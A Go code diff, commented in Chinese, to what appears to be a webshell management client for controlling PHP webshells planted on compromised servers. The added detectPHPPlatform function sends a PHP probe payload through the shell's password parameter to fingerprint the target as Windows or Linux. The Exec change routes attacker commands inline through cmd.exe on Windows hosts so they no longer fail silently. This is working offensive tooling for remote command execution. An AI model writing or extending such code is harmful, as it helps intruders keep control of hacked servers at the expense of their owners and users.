@@ -453,6 +453,12 @@ func (s *HTTPShell) probe(ctx context.Context) (ProbeInfo, error) {
 			info.Variant = "eval" // 分辨失败按 eval（两者通信协议相同，仅上报语义）
 		}
 		s.variant = info.Variant
+		// 2.5) 平台分辨：PHP_OS 以 WIN 开头 = Windows PHP。之前按语言族默认 linux，
+		// 导致 Exec 把含反斜杠/引号的命令走 scriptDrop（依赖 sh/base64），Windows
+		// 目标上这两样都不存在，命令静默失败、回显为空。
+		if p, ok := s.detectPHPPlatform(ctx); ok {
+			s.platform, info.Platform = p, p
+		}
 		// 3) 能力指纹：exec 系函数 + mail()/putenv() 可用性（无害 function_exists
 		// 探针，disable_functions 直接反映在结果里）。
 		caps, err := s.probePHPCaps(ctx)
@@ -501,6 +507,28 @@ func (s *HTTPShell) probe(ctx context.Context) (ProbeInfo, error) {
 		return info, nil
 	}
 	return info, opError("probe", "未支持的语言 %q", s.lang)
+}
+
+// detectPHPPlatform 用无害的 PHP_OS 探针分辨目标 PHP 跑在 Windows 还是 Linux。
+// 探针失败时保持语言族默认平台（不猜）。明文与加密 PHP 马共用。
+func (s *HTTPShell) detectPHPPlatform(ctx context.Context) (string, bool) {
+	m := newSentinel()
+	payload := `echo "` + m.start + `".(stripos(@php_uname('s'),'windows')===0?'windows':'linux')."` + m.end + `";`
+	body, err := s.post(ctx, url.Values{s.password: {payload}}, 0)
+	if err != nil {
+		return "", false
+	}
+	out, ok := m.extract(body)
+	if !ok {
+		return "", false
+	}
+	switch strings.TrimSpace(out) {
+	case "windows":
+		return "windows", true
+	case "linux":
+		return "linux", true
+	}
+	return "", false
 }
 
 // echoProbeCommand 构造命令回显探针：linux 用 POSIX 算术展开 $((40+2))
@@ -621,7 +649,9 @@ func (s *HTTPShell) Exec(ctx context.Context, cmd string, timeout time.Duration)
 		// Windows cmd 无 /bin/sh 与 base64 -d，维持内联（模板是 cmd /c 形态）。
 		return s.execCmd(ctx, cmd, timeout)
 	}
-	if needsScriptDrop(cmd) {
+	// scriptDrop 依赖目标侧 sh + base64；Windows PHP 两者都没有，必须内联交给
+	// cmd.exe 解析（Exec 的 php 分支走 exec()，在 Windows 上即 cmd /c）。
+	if s.platform != "windows" && needsScriptDrop(cmd) {
 		cmd = scriptDrop(cmd, tmpPrefixFrom(ctx))
 	}
 	if s.lang == "php" {
